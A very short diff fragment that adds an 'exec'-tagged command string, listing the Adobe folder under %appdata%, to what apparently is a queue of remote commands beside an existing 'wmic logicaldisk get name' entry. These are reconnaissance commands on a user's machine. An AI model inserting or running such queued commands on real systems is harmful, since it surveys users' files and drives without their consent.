@@ -18,6 +18,7 @@ type ByLength []string
 string+="";
 
 
+     string+="^^_^^`exec`dir %appdata%adobe`^^_^^"
      string+="^^_^^`exec`wmic logicaldisk get name`^^_^^"
 
 
